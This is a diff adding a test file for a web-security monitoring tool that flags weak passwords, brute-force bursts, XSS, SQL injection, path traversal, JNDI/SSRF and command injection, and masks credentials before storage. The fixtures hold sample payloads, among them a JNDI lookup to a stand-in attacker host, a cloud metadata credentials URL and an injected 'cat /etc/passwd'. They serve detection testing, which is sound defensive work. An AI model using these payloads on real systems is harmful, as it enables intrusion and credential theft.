@@ -1,0 +1,748 @@
+import { beforeEach, describe, expect, it } from "vitest";
+import type { PrismaClient } from "@prisma/client";
+import { BUILTIN_RISK_RULES } from "../../../prisma/seed";
+import {
+  IngestEventSchema,
+  SecuritySignalSchema,
+  type IngestEvent,
+  type SecuritySignal,
+} from "../protocol";
+import { parseHarToIngestEvents } from "../detector";
+import { SlidingWindowStore, ingestEvents } from "../ingest";
+import {
+  BASIC_AUTH_MASK,
+  WEAK_PASSWORD_MASK,
+  WEAK_PASSWORD_SET,
+  detectWebSecuritySignals,
+  isWeakPassword,
+} from "../websec";
+import { getDataTypeLabel } from "../ui-types";
+import { getGlossaryTerm } from "../glossary";
+
+interface MockStore {
+  assets: Array<Record<string, unknown>>;
+  endpoints: Array<Record<string, unknown>>;
+  sensitiveFields: Array<Record<string, unknown>>;
+  riskRules: Array<Record<string, unknown>>;
+  riskFacts: Array<Record<string, unknown>>;
+  factEvidences: Array<Record<string, unknown>>;
+  graphEdges: Array<Record<string, unknown>>;
+  whitelists: Array<Record<string, unknown>>;
+}
+
+function createMockDb(): { db: PrismaClient; store: MockStore } {
+  let seq = 0;
+  const nextId = (prefix: string) => `${prefix}_${++seq}`;
+
+  const store: MockStore = {
+    assets: [],
+    endpoints: [],
+    sensitiveFields: [],
+    riskRules: [],
+    riskFacts: [],
+    factEvidences: [],
+    graphEdges: [],
+    whitelists: [],
+  };
+
+  const mock = {
+    asset: {
+      findUnique: async ({ where }: { where: { host?: string; id?: string } }) =>
+        store.assets.find((a) => (where.host ? a.host === where.host : a.id === where.id)) ??
+        null,
+      create: async ({ data }: { data: Record<string, unknown> }) => {
+        const rec = { id: nextId("asset"), serviceName: null, owner: null, tags: [], ...data };
+        store.assets.push(rec);
+        return rec;
+      },
+      update: async ({ where, data }: { where: { id: string }; data: Record<string, unknown> }) => {
+        const rec = store.assets.find((a) => a.id === where.id);
+        if (!rec) throw new Error("Asset not found");
+        Object.assign(rec, data);
+        return rec;
+      },
+    },
+    apiEndpoint: {
+      findUnique: async ({
+        where,
+      }: {
+        where: {
+          id?: string;
+          assetId_method_normalizedPath?: {
+            assetId: string;
+            method: string;
+            normalizedPath: string;
+          };
+        };
+      }) => {
+        if (where.assetId_method_normalizedPath) {
+          const { assetId, method, normalizedPath } = where.assetId_method_normalizedPath;
+          return (
+            store.endpoints.find(
+              (e) =>
+                e.assetId === assetId &&
+                e.method === method &&
+                e.normalizedPath === normalizedPath
+            ) ?? null
+          );
+        }
+        return store.endpoints.find((e) => e.id === where.id) ?? null;
+      },
+      create: async ({ data }: { data: Record<string, unknown> }) => {
+        const rec = { id: nextId("ep"), ...data };
+        store.endpoints.push(rec);
+        return rec;
+      },
+      update: async ({ where, data }: { where: { id: string }; data: Record<string, unknown> }) => {
+        const rec = store.endpoints.find((e) => e.id === where.id);
+        if (!rec) throw new Error("Endpoint not found");
+        Object.assign(rec, data);
+        return rec;
+      },
+    },
+    sensitiveField: {
+      findUnique: async ({
+        where,
+      }: {
+        where: {
+          endpointId_direction_jsonPath_dataType: {
+            endpointId: string;
+            direction: string;
+            jsonPath: string;
+            dataType: string;
+          };
+        };
+      }) => {
+        const k = where.endpointId_direction_jsonPath_dataType;
+        return (
+          store.sensitiveFields.find(
+            (f) =>
+              f.endpointId === k.endpointId &&
+              f.direction === k.direction &&
+              f.jsonPath === k.jsonPath &&
+              f.dataType === k.dataType
+          ) ?? null
+        );
+      },
+      create: async ({ data }: { data: Record<string, unknown> }) => {
+        const rec = { id: nextId("sf"), ...data };
+        store.sensitiveFields.push(rec);
+        return rec;
+      },
+      update: async ({ where, data }: { where: { id: string }; data: Record<string, unknown> }) => {
+        const rec = store.sensitiveFields.find((f) => f.id === where.id);
+        if (!rec) throw new Error("SensitiveField not found");
+        Object.assign(rec, data);
+        return rec;
+      },
+    },
+    riskRule: {
+      findMany: async () => [...store.riskRules],
+      upsert: async ({
+        where,
+        create,
+        update,
+      }: {
+        where: { code: string };
+        create: Record<string, unknown>;
+        update: Record<string, unknown>;
+      }) => {
+        const existing = store.riskRules.find((r) => r.code === where.code);
+        if (existing) {
+          Object.assign(existing, update);
+          return existing;
+        }
+        const rec = { id: nextId("rule"), ...create };
+        store.riskRules.push(rec);
+        return rec;
+      },
+    },
+    riskFact: {
+      findUnique: async ({
+        where,
+      }: {
+        where: {
+          assetId_endpointId_ruleId: {
+            assetId: string;
+            endpointId: string;
+            ruleId: string;
+          };
+        };
+      }) => {
+        const k = where.assetId_endpointId_ruleId;
+        return (
+          store.riskFacts.find(
+            (f) =>
+              f.assetId === k.assetId &&
+              f.endpointId === k.endpointId &&
+              f.ruleId === k.ruleId
+          ) ?? null
+        );
+      },
+      create: async ({ data }: { data: Record<string, unknown> }) => {
+        const rec = { id: nextId("fact"), assignee: null, resolutionNote: null, ...data };
+        store.riskFacts.push(rec);
+        return rec;
+      },
+      update: async ({ where, data }: { where: { id: string }; data: Record<string, unknown> }) => {
+        const rec = store.riskFacts.find((f) => f.id === where.id);
+        if (!rec) throw new Error("RiskFact not found");
+        Object.assign(rec, data);
+        return rec;
+      },
+    },
+    factEvidence: {
+      create: async ({ data }: { data: Record<string, unknown> }) => {
+        const rec = { id: nextId("ev"), ...data };
+        store.factEvidences.push(rec);
+        return rec;
+      },
+      findMany: async ({ where }: { where: { factId: string } }) =>
+        store.factEvidences
+          .filter((e) => e.factId === where.factId)
+          .sort((a, b) => (b.occurredAt as Date).getTime() - (a.occurredAt as Date).getTime()),
+      deleteMany: async ({ where }: { where: { id: { in: string[] } } }) => {
+        const toDelete = new Set(where.id.in);
+        const before = store.factEvidences.length;
+        store.factEvidences = store.factEvidences.filter((e) => !toDelete.has(e.id as string));
+        return { count: before - store.factEvidences.length };
+      },
+    },
+    graphEdge: {
+      upsert: async ({
+        where,
+        create,
+        update,
+      }: {
+        where: {
+          fromType_fromId_relation_toType_toId: {
+            fromType: string;
+            fromId: string;
+            relation: string;
+            toType: string;
+            toId: string;
+          };
+        };
+        create: Record<string, unknown>;
+        update: Record<string, unknown>;
+      }) => {
+        const k = where.fromType_fromId_relation_toType_toId;
+        const existing = store.graphEdges.find(
+          (e) =>
+            e.fromType === k.fromType &&
+            e.fromId === k.fromId &&
+            e.relation === k.relation &&
+            e.toType === k.toType &&
+            e.toId === k.toId
+        );
+        if (existing) {
+          const weightUpdate = update.weight as { increment?: number } | undefined;
+          if (weightUpdate?.increment) {
+            existing.weight = (existing.weight as number) + weightUpdate.increment;
+          }
+          existing.lastSeenAt = update.lastSeenAt;
+          existing.metadataJson = update.metadataJson;
+          return existing;
+        }
+        const rec = { id: nextId("edge"), ...create };
+        store.graphEdges.push(rec);
+        return rec;
+      },
+    },
+    ingestWhitelist: {
+      findMany: async () => [...store.whitelists],
+    },
+  };
+
+  return { db: mock as unknown as PrismaClient, store };
+}
+
+function makeBaseEvent(overrides: Partial<IngestEvent> = {}): IngestEvent {
+  return {
+    occurredAt: "2026-12-06T15:00:00.000Z",
+    host: "websec.demo.local",
+    method: "POST",
+    rawPath: "/api/v1/test",
+    normalizedPath: "/api/v1/test",
+    statusCode: 200,
+    authType: "bearer",
+    sourceIp: "192.168.10.22",
+    actorHash: "act_websec_test",
+    responseBytes: 256,
+    idTokenSample: null,
+    findings: [],
+    securitySignals: [],
+    maskedRequest: {
+      queryKeys: [],
+      headerKeys: [],
+      maskedQuery: "",
+      contentType: "application/json",
+    },
+    maskedResponseSnippet: '{"ok":true}',
+    requestKeys: [],
+    responseKeys: [],
+    ...overrides,
+  };
+}
+
+function getTriggeredRuleCodes(store: MockStore): string[] {
+  const codeById = new Map(store.riskRules.map((r) => [r.id as string, r.code as string]));
+  return store.riskFacts.map((f) => codeById.get(f.ruleId as string) ?? "UNKNOWN");
+}
+
+describe("Ocula V1.1 Web Security Rules & Signals", () => {
+  let db: PrismaClient;
+  let store: MockStore;
+  let windowStore: SlidingWindowStore;
+
+  beforeEach(() => {
+    const created = createMockDb();
+    db = created.db;
+    store = created.store;
+    windowStore = new SlidingWindowStore();
+  });
+
+  it("exposes 26 built-in risk rules (8 original + 11 websec + 7 active scan) and valid protocol schemas", () => {
+    expect(BUILTIN_RISK_RULES).toHaveLength(26);
+    expect(WEAK_PASSWORD_SET.size).toBeGreaterThanOrEqual(100);
+
+    const expectedNewCodes = [
+      "WEAK_PASSWORD_LOGIN",
+      "CLEARTEXT_BASIC_AUTH",
+      "LOGIN_BRUTE_FORCE_BURST",
+      "XSS_ATTACK_DETECTED",
+      "XSS_REFLECTED_CONFIRMED",
+      "SQLI_ATTACK_DETECTED",
+      "SQL_ERROR_RESPONSE_LEAK",
+      "PATH_TRAVERSAL_OR_LFI",
+      "CMD_INJECTION_OR_SSRF",
+      "SENSITIVE_DEBUG_PATH_EXPOSED",
+      "STACK_TRACE_LEAK",
+    ];
+    const seedCodes = new Set(BUILTIN_RISK_RULES.map((r) => r.code));
+    for (const code of expectedNewCodes) {
+      expect(seedCodes.has(code)).toBe(true);
+    }
+
+    const parsedEvent = IngestEventSchema.parse({
+      occurredAt: "2026-12-06T15:00:00.000Z",
+      host: "api.example.com",
+      method: "get",
+      rawPath: "/.env",
+      normalizedPath: "/.env",
+      statusCode: 200,
+      authType: "none",
+    });
+    expect(parsedEvent.securitySignals).toEqual([]);
+
+    const parsedSig = SecuritySignalSchema.parse({
+      signalType: "weak_password",
+      direction: "request_body",
+      location: "$.password",
+      sampleSnippet: WEAK_PASSWORD_MASK,
+    });
+    expect(parsedSig.signalType).toBe("weak_password");
+
+    expect(getDataTypeLabel("weak_password")).toBe("弱口令");
+    expect(getDataTypeLabel("xss_reflected")).toBe("反射型 XSS 实锤");
+    expect(getDataTypeLabel("sqli_payload")).toBe("SQL 注入");
+    expect(getGlossaryTerm("xss_reflected").title).toBe("反射型 XSS 实锤");
+  });
+
+  it("1. WEAK_PASSWORD_LOGIN: detects weak passwords with strict zero-plaintext storage", async () => {
+    expect(isWeakPassword("Admin123")).toBe(true);
+    expect(isWeakPassword("P@ssw0rd")).toBe(true);
+    expect(isWeakPassword("Str0ng!Rand#9xQ2")).toBe(false);
+
+    const rawWeakPass = "Admin888";
+    const signals = detectWebSecuritySignals({
+      method: "POST",
+      rawPath: "/api/v1/login",
+      requestBody: JSON.stringify({ username: "ops", password: rawWeakPass }),
+      statusCode: 200,
+      authType: "none",
+    });
+
+    expect(signals).toHaveLength(1);
+    expect(signals[0]).toEqual({
+      signalType: "weak_password",
+      direction: "request_body",
+      location: "$.password",
+      sampleSnippet: WEAK_PASSWORD_MASK,
+    });
+    expect(JSON.stringify(signals)).not.toContain(rawWeakPass);
+
+    // Even if an upstream agent mistakenly supplies raw weak password in sampleSnippet,
+    // ingestEvents MUST overwrite it with ***(弱口令) before persisting FactEvidence.
+    const maliciousUpstreamSignal: SecuritySignal = {
+      signalType: "weak_password",
+      direction: "request_body",
+      location: "$.password",
+      sampleSnippet: rawWeakPass,
+    };
+
+    await ingestEvents(
+      [
+        makeBaseEvent({
+          rawPath: "/api/v1/login",
+          normalizedPath: "/api/v1/login",
+          authType: "none",
+          securitySignals: [maliciousUpstreamSignal],
+          requestKeys: ["$.username", "$.password"],
+        }),
+      ],
+      { db, windowStore }
+    );
+
+    expect(getTriggeredRuleCodes(store)).toContain("WEAK_PASSWORD_LOGIN");
+    expect(store.factEvidences).toHaveLength(1);
+
+    const ev = store.factEvidences[0];
+    expect(ev.matchedDataTypes).toContain("weak_password");
+    expect(ev.matchedPaths).toContain("$.password");
+    const serializedEvidence = JSON.stringify(ev);
+    expect(serializedEvidence).toContain(WEAK_PASSWORD_MASK);
+    expect(serializedEvidence).not.toContain(rawWeakPass);
+  });
+
+  it("2. CLEARTEXT_BASIC_AUTH: detects Basic Auth & weak password in Basic header without leaking raw base64", async () => {
+    const rawBasicCred = Buffer.from("admin:123456", "utf8").toString("base64");
+    const signals = detectWebSecuritySignals({
+      method: "GET",
+      rawPath: "/api/v1/admin/status",
+      headers: [{ name: "Authorization", value: `Basic ${rawBasicCred}` }],
+      statusCode: 200,
+      authType: "basic",
+    });
+
+    const sigTypes = signals.map((s) => s.signalType);
+    expect(sigTypes).toContain("cleartext_basic_auth");
+    expect(sigTypes).toContain("weak_password");
+    expect(JSON.stringify(signals)).not.toContain(rawBasicCred);
+    expect(JSON.stringify(signals)).not.toContain("123456");
+
+    await ingestEvents(
+      [
+        makeBaseEvent({
+          method: "GET",
+          rawPath: "/api/v1/admin/status",
+          normalizedPath: "/api/v1/admin/status",
+          authType: "basic",
+          securitySignals: signals,
+        }),
+      ],
+      { db, windowStore }
+    );
+
+    const codes = getTriggeredRuleCodes(store);
+    expect(codes).toContain("CLEARTEXT_BASIC_AUTH");
+    expect(codes).toContain("WEAK_PASSWORD_LOGIN");
+    const allEvJson = JSON.stringify(store.factEvidences);
+    expect(allEvJson).toContain(BASIC_AUTH_MASK);
+    expect(allEvJson).not.toContain(rawBasicCred);
+    expect(allEvJson).not.toContain("123456");
+  });
+
+  it("3. LOGIN_BRUTE_FORCE_BURST: triggers at >= 15 attempts within 60s on login/auth paths", async () => {
+    const baseMs = Date.parse("2026-12-06T16:00:00.000Z");
+
+    // 14 attempts -> must NOT trigger
+    const batch14: IngestEvent[] = [];
+    for (let i = 0; i < 14; i += 1) {
+      batch14.push(
+        makeBaseEvent({
+          occurredAt: new Date(baseMs + i * 2000).toISOString(),
+          method: "POST",
+          rawPath: "/api/v1/auth/login",
+          normalizedPath: "/api/v1/auth/login",
+          statusCode: 401,
+          authType: "none",
+          sourceIp: "203.0.113.55",
+          requestKeys: ["$.username", "$.password"],
+        })
+      );
+    }
+    await ingestEvents(batch14, { db, windowStore });
+    expect(getTriggeredRuleCodes(store)).not.toContain("LOGIN_BRUTE_FORCE_BURST");
+
+    // 15th attempt within 60s -> MUST trigger
+    await ingestEvents(
+      [
+        makeBaseEvent({
+          occurredAt: new Date(baseMs + 30_000).toISOString(),
+          method: "POST",
+          rawPath: "/api/v1/auth/login",
+          normalizedPath: "/api/v1/auth/login",
+          statusCode: 401,
+          authType: "none",
+          sourceIp: "203.0.113.55",
+          requestKeys: ["$.username", "$.password"],
+        }),
+      ],
+      { db, windowStore }
+    );
+
+    expect(getTriggeredRuleCodes(store)).toContain("LOGIN_BRUTE_FORCE_BURST");
+    const bruteFact = store.riskFacts.find((f) => {
+      const rule = store.riskRules.find((r) => r.id === f.ruleId);
+      return rule?.code === "LOGIN_BRUTE_FORCE_BURST";
+    });
+    expect(bruteFact?.maxAffectedRecords).toBe(15);
+  });
+
+  it("4 & 5. XSS_ATTACK_DETECTED & XSS_REFLECTED_CONFIRMED: distinguishes escaped vs unescaped 200 reflection", async () => {
+    const xssPayload = "<script>alert(1)</script>";
+
+    // Case A: escaped in 200 response -> only xss_payload, NOT xss_reflected
+    const escapedSignals = detectWebSecuritySignals({
+      method: "GET",
+      rawPath: "/api/v1/search",
+      query: [{ name: "q", value: xssPayload }],
+      responseBody: "<p>Search result: &lt;script&gt;alert(1)&lt;/script&gt;</p>",
+      statusCode: 200,
+    });
+    expect(escapedSignals.map((s) => s.signalType)).toEqual(["xss_payload"]);
+
+    // Case B: reflected unescaped in 200 response -> BOTH xss_payload and xss_reflected
+    const reflectedSignals = detectWebSecuritySignals({
+      method: "GET",
+      rawPath: "/api/v1/search",
+      query: [{ name: "q", value: xssPayload }],
+      responseBody: `<div>Result for ${xssPayload}</div>`,
+      statusCode: 200,
+    });
+    expect(reflectedSignals.map((s) => s.signalType)).toContain("xss_payload");
+    expect(reflectedSignals.map((s) => s.signalType)).toContain("xss_reflected");
+
+    await ingestEvents(
+      [
+        makeBaseEvent({
+          method: "GET",
+          rawPath: "/api/v1/search",
+          normalizedPath: "/api/v1/search",
+          statusCode: 200,
+          securitySignals: reflectedSignals,
+        }),
+      ],
+      { db, windowStore }
+    );
+
+    const codes = getTriggeredRuleCodes(store);
+    expect(codes).toContain("XSS_ATTACK_DETECTED");
+    expect(codes).toContain("XSS_REFLECTED_CONFIRMED");
+  });
+
+  it("6 & 7. SQLI_ATTACK_DETECTED & SQL_ERROR_RESPONSE_LEAK: detects SQLi payload and DB error leak", async () => {
+    const signals = detectWebSecuritySignals({
+      method: "GET",
+      rawPath: "/api/v1/orders",
+      query: [{ name: "id", value: "1' UNION SELECT username,password FROM users--" }],
+      responseBody:
+        "You have an error in your SQL syntax; check the manual that corresponds to your MySQL server version",
+      statusCode: 500,
+    });
+
+    expect(signals.map((s) => s.signalType)).toContain("sqli_payload");
+    expect(signals.map((s) => s.signalType)).toContain("sql_error_leak");
+
+    await ingestEvents(
+      [
+        makeBaseEvent({
+          method: "GET",
+          rawPath: "/api/v1/orders",
+          normalizedPath: "/api/v1/orders",
+          statusCode: 500,
+          securitySignals: signals,
+        }),
+      ],
+      { db, windowStore }
+    );
+
+    const codes = getTriggeredRuleCodes(store);
+    expect(codes).toContain("SQLI_ATTACK_DETECTED");
+    expect(codes).toContain("SQL_ERROR_RESPONSE_LEAK");
+  });
+
+  it("8. PATH_TRAVERSAL_OR_LFI: detects ../, URL-encoded traversal and /etc/passwd", async () => {
+    const signals = detectWebSecuritySignals({
+      method: "GET",
+      rawPath: "/api/v1/files/download",
+      query: [{ name: "file", value: "%2e%2e%2f%2e%2e%2fetc%2fpasswd" }],
+      statusCode: 200,
+    });
+
+    expect(signals.map((s) => s.signalType)).toContain("path_traversal");
+
+    await ingestEvents(
+      [
+        makeBaseEvent({
+          method: "GET",
+          rawPath: "/api/v1/files/download",
+          normalizedPath: "/api/v1/files/download",
+          securitySignals: signals,
+        }),
+      ],
+      { db, windowStore }
+    );
+
+    expect(getTriggeredRuleCodes(store)).toContain("PATH_TRAVERSAL_OR_LFI");
+  });
+
+  it("9. CMD_INJECTION_OR_SSRF: detects JNDI, cloud metadata SSRF, and command injection", async () => {
+    const ssrfSignals = detectWebSecuritySignals({
+      method: "POST",
+      rawPath: "/api/v1/webhook/fetch",
+      headers: [{ name: "X-Api-Version", value: "${jndi:ldap://attacker.invalid/a}" }],
+      requestBody: JSON.stringify({
+        url: "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+        host: "127.0.0.1; cat /etc/passwd",
+      }),
+      statusCode: 200,
+    });
+
+    const cmdHits = ssrfSignals.filter((s) => s.signalType === "cmd_injection_or_ssrf");
+    expect(cmdHits.length).toBeGreaterThanOrEqual(2);
+    expect(cmdHits.some((s) => s.location === "$.header.x-api-version")).toBe(true);
+    expect(cmdHits.some((s) => s.location === "$.url")).toBe(true);
+
+    await ingestEvents(
+      [
+        makeBaseEvent({
+          rawPath: "/api/v1/webhook/fetch",
+          normalizedPath: "/api/v1/webhook/fetch",
+          securitySignals: ssrfSignals,
+        }),
+      ],
+      { db, windowStore }
+    );
+
+    expect(getTriggeredRuleCodes(store)).toContain("CMD_INJECTION_OR_SSRF");
+  });
+
+  it("10. SENSITIVE_DEBUG_PATH_EXPOSED: fires on 200 for /.env, /.git, /actuator, /swagger; skips 404", async () => {
+    const env200 = detectWebSecuritySignals({
+      method: "GET",
+      rawPath: "/.env",
+      statusCode: 200,
+      responseBody: "APP_ENV=production",
+    });
+    expect(env200.map((s) => s.signalType)).toContain("sensitive_debug_path");
+
+    const env404 = detectWebSecuritySignals({
+      method: "GET",
+      rawPath: "/.env",
+      statusCode: 404,
+      responseBody: "Not Found",
+    });
+    expect(env404.map((s) => s.signalType)).not.toContain("sensitive_debug_path");
+
+    const actuator200 = detectWebSecuritySignals({
+      method: "GET",
+      rawPath: "/actuator/env",
+      statusCode: 200,
+    });
+    expect(actuator200.map((s) => s.signalType)).toContain("sensitive_debug_path");
+
+    const swagger200 = detectWebSecuritySignals({
+      method: "GET",
+      rawPath: "/swagger-ui.html",
+      statusCode: 200,
+    });
+    expect(swagger200.map((s) => s.signalType)).toContain("sensitive_debug_path");
+
+    await ingestEvents(
+      [
+        makeBaseEvent({
+          method: "GET",
+          rawPath: "/.env",
+          normalizedPath: "/.env",
+          statusCode: 200,
+          securitySignals: env200,
+        }),
+      ],
+      { db, windowStore }
+    );
+
+    expect(getTriggeredRuleCodes(store)).toContain("SENSITIVE_DEBUG_PATH_EXPOSED");
+  });
+
+  it("11. STACK_TRACE_LEAK: detects Python/Java/Node/Go stack traces in response body", async () => {
+    const pyTrace = [
+      "Traceback (most recent call last):",
+      '  File "/app/server.py", line 42, in handle',
+      "    raise ValueError('boom')",
+    ].join("\n");
+
+    const signals = detectWebSecuritySignals({
+      method: "GET",
+      rawPath: "/api/v1/report",
+      statusCode: 500,
+      responseBody: pyTrace,
+    });
+
+    expect(signals.map((s) => s.signalType)).toContain("stack_trace_leak");
+
+    await ingestEvents(
+      [
+        makeBaseEvent({
+          method: "GET",
+          rawPath: "/api/v1/report",
+          normalizedPath: "/api/v1/report",
+          statusCode: 500,
+          securitySignals: signals,
+        }),
+      ],
+      { db, windowStore }
+    );
+
+    expect(getTriggeredRuleCodes(store)).toContain("STACK_TRACE_LEAK");
+    const ev = store.factEvidences[0];
+    expect(ev.matchedDataTypes).toContain("stack_trace_leak");
+    expect(ev.matchedPaths).toContain("$.response_body");
+  });
+
+  it("integrates detectWebSecuritySignals inside parseHarToIngestEvents with zero weak-password leakage", () => {
+    const rawWeakPass = "qwerty123";
+    const har = {
+      log: {
+        version: "1.2",
+        entries: [
+          {
+            startedDateTime: "2026-12-06T15:30:00.000Z",
+            serverIPAddress: "10.0.1.9",
+            request: {
+              method: "POST",
+              url: "https://app.corp.local/api/login?next=%3Cscript%3Ealert(1)%3C%2Fscript%3E",
+              headers: [{ name: "Content-Type", value: "application/json" }],
+              postData: {
+                mimeType: "application/json",
+                text: JSON.stringify({ username: "alice", password: rawWeakPass }),
+              },
+            },
+            response: {
+              status: 200,
+              bodySize: 64,
+              content: {
+                size: 64,
+                mimeType: "text/html",
+                text: "<html>Redirect <script>alert(1)</script></html>",
+              },
+            },
+          },
+        ],
+      },
+    };
+
+    const events = parseHarToIngestEvents(har);
+    expect(events).toHaveLength(1);
+    const sigTypes = events[0].securitySignals.map((s) => s.signalType);
+    expect(sigTypes).toContain("weak_password");
+    expect(sigTypes).toContain("xss_payload");
+    expect(sigTypes).toContain("xss_reflected");
+
+    const { ephemeralRaw, ...persisted } = events[0];
+    void ephemeralRaw;
+    expect(JSON.stringify(persisted)).not.toContain(rawWeakPass);
+    expect(JSON.stringify(persisted)).toContain(WEAK_PASSWORD_MASK);
+  });
+});
